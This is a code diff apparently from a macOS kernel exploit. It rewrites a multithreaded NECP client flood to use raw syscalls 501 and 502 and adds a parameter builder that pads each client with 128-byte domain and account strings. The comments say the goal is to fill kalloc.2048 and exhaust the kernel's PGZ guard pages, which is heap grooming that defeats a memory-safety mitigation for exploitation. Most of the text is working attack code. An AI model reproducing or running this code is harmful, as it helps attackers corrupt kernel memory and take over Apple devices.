@@ -29,15 +29,8 @@
 #include <sys/ioctl.h>
 #include <pthread.h>
 
-/* NECP headers */
-#define NECP_OPEN_FLAG_OBSERVER 0x1
-#define NECP_CLIENT_ACTION_ADD 1
-
-/* NECP syscall wrappers */
-extern int necp_open(int flags);
-extern int necp_client_action(int necp_fd, uint32_t action,
-    unsigned char *client_id, size_t client_id_len,
-    unsigned char *buffer, size_t buffer_len);
+/* NECP via raw syscalls (501=necp_open, 502=necp_client_action) */
+#include <sys/syscall.h>
 
 #define CANARY_BYTE 0x42
 #define PROP_SIZE 5120
@@ -59,30 +52,53 @@ static void logmsg(const char *fmt, ...) {
     }
 }
 
+/* Build NECP client parameters — domain+account strings maximize per-client alloc */
+static int build_necp_params(char *buf, int bufsize, int pid) {
+    int off = 0;
+    /* APPLICATION type (1) */
+    buf[off++] = 1;
+    *(uint32_t*)(buf+off) = 4; off += 4;
+    *(uint32_t*)(buf+off) = pid; off += 4;
+    /* DOMAIN type (3) — 128 bytes stored in kernel */
+    buf[off++] = 3;
+    *(uint32_t*)(buf+off) = 128; off += 4;
+    memset(buf+off, 'D', 128);
+    buf[off + 127] = 0;
+    off += 128;
+    /* ACCOUNT type (4) — 128 bytes stored in kernel */
+    buf[off++] = 4;
+    *(uint32_t*)(buf+off) = 128; off += 4;
+    memset(buf+off, 'A', 128);
+    buf[off + 127] = 0;
+    off += 128;
+    return off;
+}
+
 /*
- * NECP flood thread — creates clients as fast as possible
+ * NECP flood thread — creates clients via syscall(501/502)
  * Each client allocates ~2.2KB in kalloc.2048
- * Goal: consume all PGZ guard pages across all zones
+ * Goal: consume PGZ guard pages across all zones
  */
 static void *necp_flood_thread(void *arg) {
     int thread_id = (int)(long)arg;
-    int necp_fd = necp_open(NECP_OPEN_FLAG_OBSERVER);
+    int necp_fd = (int)syscall(501, 0, 0);  /* necp_open */
     if (necp_fd < 0) {
-        logmsg("  [NECP-%d] open failed: %d\n", thread_id, necp_fd);
+        logmsg("  [NECP-%d] open failed: %s\n", thread_id, strerror(errno));
         return NULL;
     }
 
-    unsigned char client_id[16];
-    /* NECP client parameters — minimal valid buffer */
-    unsigned char params[512];
-    memset(params, 0, sizeof(params));
+    char params[512];
+    int plen = build_necp_params(params, sizeof(params), getpid());
+    char client_id[16] = {0};
 
     int count = 0;
     while (necp_running && count < 50000) {
-        int ret = necp_client_action(necp_fd, NECP_CLIENT_ACTION_ADD,
-                                      client_id, sizeof(client_id),
-                                      params, sizeof(params));
-        if (ret == 0) count++;
+        long r = syscall(502, necp_fd, 1, client_id, 16, params, plen);
+        if (r == 0) count++;
+        else if (count == 0 && r < 0) {
+            logmsg("  [NECP-%d] client_action failed: %s\n", thread_id, strerror(errno));
+            break;
+        }
         if (count % 10000 == 0 && count > 0)
             logmsg("  [NECP-%d] %d clients created\n", thread_id, count);
     }
